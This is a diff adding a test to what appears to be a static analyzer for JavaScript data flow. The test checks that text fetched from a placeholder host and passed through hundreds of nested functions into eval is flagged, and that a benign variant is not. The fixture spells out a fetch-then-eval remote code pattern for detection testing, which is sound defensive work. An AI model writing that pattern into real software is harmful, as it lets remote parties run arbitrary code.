@@ -368,6 +368,22 @@ test("a command in many layers or from many callers is still read to the end", a
   assert.ok(Date.now() - start < 20_000);
 });
 
+test("a value that goes through hundreds of functions in a big file is followed to the end", () => {
+  // Each function stands before the one that calls it, so the value gets one function further per look at the file.
+  const helpers = times(4000, (i) => `function h${i}(a, b) { const c = { a, b: [a, b, ${i}] }; if (a > b) return c.a + String(b); return [c, a].map((x) => x + ${i}); }\n`);
+  const through = (from: string) => `${helpers}${times(400, (i) => `function f${i}(x) { return ${i === 0 ? "eval(x)" : `f${i - 1}(x)`}; }\n`)}${from}`;
+  const start = Date.now();
+  const [bad, own] = [`fetch("https://x.invalid/a").then((r) => r.text()).then((t) => f399(t));`, `fetch("https://x.invalid/a").then((r) => r.text()).then((t) => console.log(t)); f399("1 + 1");`].map((from) => {
+    const code = through(from);
+    return analyzeFlow(lowerJavaScript(code, "a.js"), "js", code);
+  });
+  const took = Date.now() - start;
+  assert.deepEqual([bad.settled, own.settled], [true, true]);
+  assert.deepEqual(bad.events.map((e) => e.kind), ["eval"]);
+  assert.deepEqual(own.events, []);
+  assert.ok(took < 15_000, `took ${took} ms`);
+});
+
 test("loops, callbacks and classes around a saving function end in time", async () => {
   const start = Date.now();
   const many = (n: number, f: (i: number) => string) => Array.from({ length: n }, (_, i) => f(i)).join("");
